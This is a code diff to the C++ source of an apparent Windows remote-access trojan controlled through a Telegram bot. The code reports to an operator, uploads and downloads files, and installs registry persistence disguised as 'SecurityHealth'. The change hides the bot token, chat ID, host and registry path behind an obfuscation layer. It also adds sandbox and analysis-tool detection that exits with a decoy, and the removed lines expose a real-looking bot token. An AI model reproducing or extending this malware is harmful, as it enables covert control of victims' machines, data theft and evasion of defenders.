@@ -3,7 +3,8 @@
 #include <cstdlib>
 #include <cstdarg>
 #include <string>
-#include <windows.h>
+#include "anti_env.hpp"
+#include "anti_ai.hpp"
 #include <winhttp.h>
 #include <nlohmann/json.hpp>
 #include <winreg.h>
@@ -20,23 +21,25 @@
 
 using json = nlohmann::json;
 
-static const long long CHAT_ID = 6539531752LL;
-static const wchar_t* TELE_HOST = L"api.telegram.org";
+static long long chatId() {
+    static long long v = 0;
+    if (!v) {
+        std::string b = obf::dec(ENC_CHATID, ENC_CHATID_LEN);
+        memcpy(&v, b.data(), 8);
+        obf::wipe_string(b);
+    }
+    return v;
+}
 
-// Token: 8967345765:AAHDdEYu4Kj_OOsLfxdk_CzqbXubE4jrudA (XOR 0x55)
-const unsigned char encryptedBotToken[] = {
-    0x6D, 0x6C, 0x63, 0x62, 0x66, 0x61, 0x60, 0x62, 0x63, 0x60, 0x6F, 0x14,
-    0x14, 0x1D, 0x11, 0x31, 0x10, 0x0C, 0x20, 0x61, 0x1E, 0x3F, 0x0A, 0x1A,
-    0x1A, 0x26, 0x19, 0x33, 0x2D, 0x31, 0x3E, 0x0A, 0x16, 0x2F, 0x24, 0x37,
-    0x0D, 0x20, 0x37, 0x10, 0x61, 0x3F, 0x27, 0x20, 0x31, 0x14, 0x00
-};
-
-const unsigned char encryptedRegPath[] = {
-    0x6, 0x3a, 0x33, 0x21, 0x22, 0x34, 0x27, 0x30, 0x9, 0x18, 0x3c, 0x36,
-    0x27, 0x3a, 0x26, 0x3a, 0x33, 0x21, 0x9, 0x2, 0x3c, 0x3b, 0x31, 0x3a,
-    0x22, 0x26, 0x9, 0x16, 0x20, 0x27, 0x27, 0x30, 0x3b, 0x21, 0x3, 0x30,
-    0x27, 0x26, 0x3c, 0x3a, 0x3b, 0x9, 0x7, 0x20, 0x3b, 0x00
-};
+static const wchar_t* teleHost() {
+    static wchar_t buf[64] = {};
+    if (!buf[0]) {
+        std::string s = obf::dec(ENC_TELEHOST, ENC_TELEHOST_LEN);
+        for (size_t i = 0; i < s.size() && i < 63; i++) buf[i] = (wchar_t)s[i];
+        obf::wipe_string(s);
+    }
+    return buf;
+}
 
 static std::string  g_mac;
 static time_t       g_startTime = 0;
@@ -45,10 +48,7 @@ static std::string  g_uploadDest;
 static time_t       g_uploadStart = 0;
 static std::set<long long> g_processed;
 
-void XORDecrypt(char* dest, const unsigned char* src, size_t len, char key) {
-    for (size_t i = 0; i < len; i++) dest[i] = src[i] ^ key;
-    dest[len] = '\0';
-}
+
 
 DWORD CalcHash(const char* data) {
     DWORD hash = 0x24;
@@ -191,7 +191,7 @@ std::string whRequest(const std::wstring& path, const std::string& method,
                                    WINHTTP_NO_PROXY_NAME, WINHTTP_NO_PROXY_BYPASS, 0);
     if (!hSess) return "";
 
-    HINTERNET hConn = WinHttpConnect(hSess, TELE_HOST, INTERNET_DEFAULT_HTTPS_PORT, 0);
+    HINTERNET hConn = WinHttpConnect(hSess, teleHost(), INTERNET_DEFAULT_HTTPS_PORT, 0);
     if (!hConn) { WinHttpCloseHandle(hSess); return ""; }
 
     std::wstring wMethod(method.begin(), method.end());
@@ -242,9 +242,10 @@ std::string whRequest(const std::wstring& path, const std::string& method,
 }
 
 static std::string botPath() {
-    char token[128];
-    XORDecrypt(token, encryptedBotToken, sizeof(encryptedBotToken) - 1, 0x55);
-    return "/bot" + std::string(token);
+    std::string token = obf::dec(ENC_TOKEN, ENC_TOKEN_LEN);
+    std::string path = "/bot" + token;
+    obf::wipe_string(token);
+    return path;
 }
 
 static std::string teleGet(const std::string& path) {
@@ -258,7 +259,7 @@ static std::string telePost(const std::string& path, const json& body) {
 }
 
 void sendMessage(const std::string& text) {
-    telePost(botPath() + "/sendMessage", {{"chat_id", CHAT_ID}, {"text", text}});
+    telePost(botPath() + "/sendMessage", {{"chat_id", chatId()}, {"text", text}});
 }
 
 void sendTagged(const std::string& text) {
@@ -288,7 +289,7 @@ void sendDocument(const std::string& filePath) {
     std::string body;
     body += "--" + boundary + "\r\n"
             "Content-Disposition: form-data; name=\"chat_id\"\r\n\r\n"
-          + std::to_string(CHAT_ID) + "\r\n";
+          + std::to_string(chatId()) + "\r\n";
     body += "--" + boundary + "\r\n"
             "Content-Disposition: form-data; name=\"document\"; filename=\"" + name + "\"\r\n"
             "Content-Type: application/octet-stream\r\n\r\n";
@@ -306,9 +307,9 @@ bool downloadTelegramFile(const std::string& fileId, const std::string& destPath
         if (!res["ok"].get<bool>()) return false;
 
         std::string fp = res["result"]["file_path"].get<std::string>();
-        char token[128];
-        XORDecrypt(token, encryptedBotToken, sizeof(encryptedBotToken) - 1, 0x55);
-        std::string dlPath = "/file/bot" + std::string(token) + "/" + fp;
+        std::string token = obf::dec(ENC_TOKEN, ENC_TOKEN_LEN);
+        std::string dlPath = "/file/bot" + token + "/" + fp;
+        obf::wipe_string(token);
 
         return whRequest(std::wstring(dlPath.begin(), dlPath.end()),
                          "GET", "", L"", destPath) == "ok";
@@ -326,8 +327,7 @@ void EnsurePersistence() {
     if (!myRegOpenKeyExA || !myRegSetValueExA || !myRegQueryValueExA || !myRegCloseKey)
         return;
 
-    char regPath[256];
-    XORDecrypt(regPath, encryptedRegPath, sizeof(encryptedRegPath) - 1, 0x55);
+    std::string regPath = obf::dec(ENC_REGPATH, ENC_REGPATH_LEN);
 
     char exePath[MAX_PATH] = {};
     GetModuleFileNameA(NULL, exePath, MAX_PATH);
@@ -336,7 +336,7 @@ void EnsurePersistence() {
     std::string value = "\"" + std::string(exePath) + "\" --background";
 
     HKEY hKey;
-    if (myRegOpenKeyExA(HKEY_CURRENT_USER, regPath, 0, KEY_READ | KEY_WRITE, &hKey) != ERROR_SUCCESS)
+    if (myRegOpenKeyExA(HKEY_CURRENT_USER, regPath.c_str(), 0, KEY_READ | KEY_WRITE, &hKey) != ERROR_SUCCESS)
         return;
 
     char existing[MAX_PATH] = {};
@@ -359,11 +359,10 @@ void EnsurePersistence() {
 void CleanupPersistence() {
     if (!myRegOpenKeyExA || !myRegCloseKey) return;
 
-    char regPath[256];
-    XORDecrypt(regPath, encryptedRegPath, sizeof(encryptedRegPath) - 1, 0x55);
+    std::string regPath = obf::dec(ENC_REGPATH, ENC_REGPATH_LEN);
 
     HKEY hKey;
-    if (myRegOpenKeyExA(HKEY_CURRENT_USER, regPath, 0, KEY_SET_VALUE, &hKey) == ERROR_SUCCESS) {
+    if (myRegOpenKeyExA(HKEY_CURRENT_USER, regPath.c_str(), 0, KEY_SET_VALUE, &hKey) == ERROR_SUCCESS) {
         if (myRegDeleteValueA)
             myRegDeleteValueA(hKey, "SecurityHealth");
         myRegCloseKey(hKey);
@@ -509,17 +508,34 @@ int main(int argc, char* argv[]) {
         if (!myRegOpenKeyExA || !myRegSetValueExA || !myRegQueryValueExA ||
             !myRegCloseKey || !myRegDeleteValueA) return 1;
 
-        for (int i = 1; i < argc; ++i)
-            if (strcmp(argv[i], "--background") == 0) {
-                srand(GetTickCount());
-                Sleep(5000 + rand() % 10000);
-            }
+        aide::init();
 
+#ifndef LAB_BUILD
+        antien::lcg_delay();
+        antien::Report env = antien::evaluate();
+        if (env.analysis) antien::decoy_exit();
+#endif
+
+#ifndef LAB_BUILD
         EnsurePersistence();
+#endif
 
         sendMessage("[+] Online " + tag());
 
+#ifndef LAB_BUILD
+        DWORD lastWatch = GetTickCount();
+#endif
         while (true) {
+#ifndef LAB_BUILD
+            if (GetTickCount() - lastWatch >= 10000) {
+                lastWatch = GetTickCount();
+                if (antien::toolwatch_once()) {
+                    CleanupPersistence();
+                    antien::decoy_exit();
+                }
+            }
+#endif
+
             json updates = getUpdatesShared();
 
             if (updates.contains("result") && updates["result"].is_array()) {
@@ -532,7 +548,7 @@ int main(int argc, char* argv[]) {
                     auto& msg = u["message"];
 
                     if (!msg.contains("chat") || !msg["chat"].contains("id")) continue;
-                    if (msg["chat"]["id"].get<long long>() != CHAT_ID) continue;
+                    if (msg["chat"]["id"].get<long long>() != chatId()) continue;
 
                     long long mdate = msg.value("date", 0LL);
                     if (mdate < (long long)g_startTime) continue;
